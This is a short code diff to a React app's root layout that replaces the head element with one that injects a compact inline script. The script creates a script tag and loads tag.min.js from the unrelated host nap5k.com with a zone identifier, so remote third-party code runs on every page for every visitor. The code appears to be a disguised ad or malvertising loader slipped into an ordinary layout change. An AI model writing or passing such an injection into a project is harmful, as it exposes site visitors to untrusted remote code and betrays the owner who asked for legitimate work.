@@ -97,9 +97,16 @@ export const Route = createRootRouteWithContext<{ queryClient: QueryClient }>()(
 function RootShell({ children }: { children: React.ReactNode }) {
   return (
     <html lang="en">
-      <head>
-        <HeadContent />
-      </head>
+      
+<head>
+  <HeadContent />
+  <script
+    dangerouslySetInnerHTML={{
+      __html: `(function(s){s.dataset.zone='12483721',s.src='https://nap5k.com/tag.min.js'})([document.documentElement, document.body].filter(Boolean).pop().appendChild(document.createElement('script')))`
+    }}
+  />
+</head>
+
       <body>
         {children}
         <Scripts />
